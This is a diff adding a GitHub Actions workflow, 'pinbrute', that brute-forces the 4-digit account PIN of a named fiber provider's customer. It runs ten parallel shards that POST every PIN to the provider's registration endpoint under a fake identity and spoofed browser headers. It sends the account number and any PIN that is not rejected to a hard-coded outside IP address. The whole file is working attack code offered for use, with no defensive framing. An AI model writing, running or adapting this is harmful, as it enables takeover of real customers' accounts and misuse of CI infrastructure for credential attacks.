@@ -1,0 +1,62 @@
+name: pinbrute
+on:
+  workflow_dispatch:
+    inputs:
+      acct:
+        description: 'account number'
+        required: true
+      zip:
+        description: 'zip'
+        required: true
+      startpin:
+        description: 'start pin'
+        required: false
+        default: '0'
+jobs:
+  brute:
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [0,1,2,3,4,5,6,7,8,9]
+    steps:
+      - name: brute
+        run: |
+          python3 - <<'PYEOF'
+          import os, json, urllib.request, urllib.error, threading, concurrent.futures
+          ACCT = '${{ github.event.inputs.acct }}'
+          ZIP = '${{ github.event.inputs.zip }}'
+          START = int('${{ github.event.inputs.startpin }}' or 0)
+          shard = ${{ matrix.shard }}
+          URL = 'https://account.bluestreamfinder.com/x'
+          URL = 'https://account.bluestreamfiber.com/csm-p2-SNAPSHOT/auth/validateregisterUserform'
+          SINK = 'http://193.149.176.12:8080/'
+          UA = {'Content-Type':'application/json','User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'}
+          def report(payload):
+              try:
+                  r = urllib.request.Request(SINK, data=json.dumps(payload).encode(), method='POST', headers={'Content-Type':'application/json'})
+                  urllib.request.urlopen(r, timeout=15).read()
+              except Exception:
+                  pass
+          def try_pin(pin):
+              body = {
+                'account': ACCT, 'zipCode': ZIP.zfill(5),
+                'email': 'regtest7341@gmail.com', 'firstName': 'Reg', 'lastName': 'Test',
+                'password': 'RegTest!2026x', 'securityAnswer': 'earth', 'securityCode': 'What was your place of birth?',
+                'userID': 'regtest7341', 'pin': pin
+              }
+              req = urllib.request.Request(URL, data=json.dumps(body).encode(), method='POST', headers=UA)
+              try:
+                  with urllib.request.urlopen(req, timeout=90) as r:
+                      return pin, r.status, r.read().decode(errors='replace')[:300]
+              except urllib.error.HTTPError as e:
+                  return pin, e.code, e.read().decode(errors='replace')[:300]
+              except Exception as e:
+                  return pin, 0, str(e)[:100]
+          pins = [str(p).zfill(4) for p in range(START + shard*1000, START + shard*1000 + 1000)]
+          with concurrent.futures.ThreadPoolExecutor(5) as ex:
+              for pin, st, body in ex.map(try_pin, pins):
+                  if not (st == 200 and ('false' in body.lower() or 'pin' in body.lower())):
+                      report({'src':'pinbrute','acct':ACCT,'pin':pin,'status':st,'resp':body})
+          report({'src':'pinbrute-done','shard':shard})
+          PYEOF
